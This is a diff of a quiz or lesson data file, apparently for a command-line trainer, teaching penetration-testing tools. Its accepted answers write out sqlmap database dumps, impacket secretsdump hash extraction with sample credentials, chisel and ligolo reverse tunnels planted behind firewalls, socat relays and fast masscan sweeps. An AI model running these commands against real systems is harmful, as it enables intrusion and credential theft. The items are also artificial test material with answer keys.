@@ -2,27 +2,33 @@ name: pro
 boss: operator
 base: 28
 flavor: The kit real engagements run -- described here, never launched, because none of it has a safe stand-in.
-brief: The one rule, always, said one more time because these are the
-brief: sharpest tools on the stick: only ever aim them at a machine you own
-brief: or have written permission to test. Every example here names
-brief: ``127.0.0.1`` -- yourself -- as the target, even though on a real
-brief: engagement the target is someone else's network. `sqlmap` and
-brief: `impacket` attack a web app and a Windows network; `chisel`, `socat`,
-brief: and `ligolo` tunnel through a firewall; `masscan` scans a whole range
-brief: fast; `whois` looks up who owns an address. None of them run here --
-brief: there is no safe local stand-in -- so know the invocation, and never
-brief: point it anywhere but home.
+brief: The one rule, always: only ever aim these at a machine you own or have
+brief: written permission to test. Every example here names ``127.0.0.1`` --
+brief: yourself -- even though a real engagement targets someone else's network.
+brief: None of them run here, since there is no safe stand-in, so know the
+brief: invocation and never point it anywhere but home.
+brief:
+brief: `sqlmap` and `impacket` break in: one tricks a web app into leaking its
+brief: database, the other pulls password hashes out of a Windows network.
+brief: `chisel`, `socat` and `ligolo` are tunnels -- a pipe through a firewall's
+brief: wall, so traffic goes where it could not go directly.
+brief: `masscan` knocks on every door in a range, fast; `whois` looks up who
+brief: owns an address.
 ---
-q: {find and dump the databases behind a sql injection at|pull every database out through a sql injection at|grind through the sql injection until the databases spill out at} ``127.0.0.1``, with `sqlmap`
+setup: a web form that pastes your text straight into a database question can be tricked into answering questions it should not
+q: {list the databases behind|find which databases sit behind|see what databases hide behind} the sql injection at ``http://127.0.0.1/item?id=1``, with `sqlmap`
 a: sh ~/tools/xexec -t ~/tools/python bin/python3 ~/tools/sqlmap/sqlmap.py -u 'http://127.0.0.1/item?id=1' --batch --dbs
 a: python3 ~/tools/sqlmap/sqlmap.py -u 'http://127.0.0.1/item?id=1' --batch --dbs
+a: python3 ~/tools/sqlmap/sqlmap.py -u 'http://127.0.0.1/item?id=1' --dbs --batch
+a: python3 ~/tools/sqlmap/sqlmap.py -u "http://127.0.0.1/item?id=1" --batch --dbs
 ref: sqlmap
 teach: sqlmap
 why: live-net
 eg: python3 sqlmap.py -u 'http://127.0.0.1/page?id=2' --batch --dbs
 hint: -u the vulnerable url, --batch answers every prompt itself, --dbs lists the databases it finds
 ---
-q: {dump the password hashes from a Windows host you already have creds for, at|you're already in with valid credentials on a Windows machine -- rip its hashes out, at|use those Windows creds to rip the password hashes out of the host at} ``127.0.0.1``, with `impacket`'s `secretsdump.py`
+setup: a valid Windows login is enough to ask that machine for the password hashes it stores
+q: {dump the password hashes from a Windows host you already have creds for, at|you're already in with valid credentials on a Windows machine -- rip its hashes out, at|use those Windows creds to rip the password hashes out of the host at} ``127.0.0.1``, with `impacket`'s `secretsdump.py` -- domain ``DOMAIN``, user ``user``, password ``pass``
 a: sh ~/tools/xexec -t ~/tools/python bin/python3 ~/tools/impacket/secretsdump.py DOMAIN/user:pass@127.0.0.1
 a: python3 ~/tools/impacket/secretsdump.py DOMAIN/user:pass@127.0.0.1
 ref: impacket
@@ -31,8 +37,12 @@ why: live-net
 eg: python3 secretsdump.py CORP/admin:hunter2@10.0.0.5
 hint: secretsdump.py, then domain/user:pass@host -- 70 more scripts live in the same folder
 ---
+setup: a firewall only lets web traffic out; a tunnel hides your traffic inside a web connection, like a pipe through a wall
 q: {stand up a reverse-tunnel server on your own box, port 8080, with|get a reverse-tunnel listener running locally on port 8080, with|you need a way back in from outside a firewall -- open a reverse-tunnel server on port 8080, using} `chisel`
 a: chisel server -p 8080 --reverse
+a: chisel server --reverse -p 8080
+a: chisel server --port 8080 --reverse
+a: chisel server --reverse --port 8080
 a: sh ~/tools/xexec chisel server -p 8080 --reverse
 ref: chisel
 teach: chisel
@@ -40,9 +50,11 @@ why: live-net
 eg: chisel server -p 9090 --reverse
 hint: server mode, -p the port it listens on, --reverse lets a client dial in from the far side
 ---
+setup: one machine must reach a port that only another machine can see -- socat sits in the middle and passes bytes both ways
 q: {forward a listener on port 9000 to port 445 on|take anything hitting port 9000 and relay it to port 445 on|bridge port 9000 through to port 445 on} ``127.0.0.1``, with `socat`
 a: socat TCP-LISTEN:9000,fork TCP:127.0.0.1:445
 a: socat TCP-LISTEN:9000,fork,reuseaddr TCP:127.0.0.1:445
+a: socat TCP-LISTEN:9000,reuseaddr,fork TCP:127.0.0.1:445
 a: sh ~/tools/xexec socat TCP-LISTEN:9000,fork TCP:127.0.0.1:445
 ref: socat
 teach: socat
@@ -50,6 +62,7 @@ why: live-net
 eg: socat TCP-LISTEN:8000,fork TCP:10.0.0.5:80
 hint: TCP-LISTEN with fork accepts more than one connection, then the destination host:port
 ---
+setup: ligolo is a tunnel with two halves -- the proxy is the end you sit at, and the agent is the end planted inside the far network
 q: {start the operator side with a self-signed cert, using|bring up the operator console behind a self-signed cert, with|spin up the proxy's control console, self-signed cert and all, using} `ligolo-proxy`
 a: ligolo-proxy -selfcert
 a: sh ~/tools/xexec ligolo-proxy -selfcert
@@ -59,6 +72,7 @@ why: live-net
 eg: ligolo-proxy -laddr 0.0.0.0:443 -selfcert
 hint: -selfcert skips needing a real certificate for the tunnel
 ---
+setup: the planted end dials out to you, so no firewall has to let anything in
 q: {connect back to a proxy waiting on|have the agent phone home to the proxy sitting on|point the agent at the proxy that's listening on} ``127.0.0.1``, port 11601, with `ligolo-agent`
 a: ligolo-agent -connect 127.0.0.1:11601
 a: ligolo-agent -connect 127.0.0.1:11601 -ignore-cert
@@ -69,8 +83,11 @@ why: live-net
 eg: ligolo-agent -connect 10.0.0.5:443 -ignore-cert
 hint: -connect host:port of the proxy; -ignore-cert matches its -selfcert
 ---
+setup: you want to know which of a machine's 65535 doors are open, and an ordinary scanner would take hours
 q: {scan every port on|sweep the full port range on|blow through all 65535 ports on} ``127.0.0.1`` fast, with `masscan`
 a: masscan -p1-65535 127.0.0.1 --rate 10000
+a: masscan 127.0.0.1 -p1-65535 --rate 10000
+a: masscan -p1-65535 --rate 10000 127.0.0.1
 a: sh ~/tools/xexec masscan -p1-65535 127.0.0.1 --rate 10000
 ref: masscan
 teach: masscan
@@ -78,6 +95,7 @@ why: live-net
 eg: masscan -p1-65535 10.0.0.0/24 --rate 10000
 hint: -p the port range, the address (or range) last, --rate packets per second
 ---
+setup: every public address belongs to someone, and a public registry will tell you who
 q: {ask the public registry who owns|look up who owns|find out who's behind} ``127.0.0.1``, with `whois`
 a: whois 127.0.0.1
 a: sh ~/tools/xexec whois 127.0.0.1
